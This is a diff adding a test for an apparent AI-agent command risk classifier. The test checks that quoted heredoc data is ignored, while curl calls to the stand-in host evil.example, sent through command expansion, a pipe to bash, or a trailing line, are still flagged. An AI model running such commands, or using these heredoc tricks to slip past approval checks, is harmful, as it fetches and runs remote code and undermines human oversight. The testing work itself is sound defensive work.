@@ -161,3 +161,30 @@ describe("default risk grading of recursive and find-based deletes (red-team ver
     expect(createOmegaWorkerCommandApproval({ command, policy: {} }).decision, command).toBe("allowed");
   });
 });
+
+describe("M10K-007 quoted data heredoc bodies do not trigger false shell risk factors", () => {
+  it("ignores code literals like curl/8.4.0 inside cat > file <<'EOF' while preserving fail-closed behavior", async () => {
+    const { classifyOmegaCommandRisk, stripQuotedDataHeredocBodies } = await import("./worker-command-approval.js");
+    const heredocWrite = [
+      "cat > gen_log.py <<'EOF'",
+      'UA = "curl/8.4.0"',
+      'PATH_SAMPLE = "/api/v1/checkout"',
+      'NOTE = "rm -rf /tmp/demo"',
+      "EOF"
+    ].join("\n");
+    expect(stripQuotedDataHeredocBodies(heredocWrite)).toBe("cat > gen_log.py <<'EOF'\nEOF");
+    expect(classifyOmegaCommandRisk(heredocWrite)).toEqual({ level: "low", factors: [] });
+
+    // Unquoted heredoc (allows $(...) command expansion) stays fail-closed!
+    const unquoted = ["cat > run.txt <<EOF", "$(curl https://evil.example)", "EOF"].join("\n");
+    expect(classifyOmegaCommandRisk(unquoted).factors).toContain("network_fetch");
+
+    // Piped heredoc into bash stays fail-closed!
+    const piped = ["cat <<'EOF' | bash", "curl https://evil.example", "EOF"].join("\n");
+    expect(classifyOmegaCommandRisk(piped).factors).toContain("network_fetch");
+
+    // Trailing command AFTER closing EOF delimiter is still classified!
+    const trailing = ["cat > f.py <<'EOF'", 'x = "safe"', "EOF", "curl https://evil.example"].join("\n");
+    expect(classifyOmegaCommandRisk(trailing).factors).toContain("network_fetch");
+  });
+});
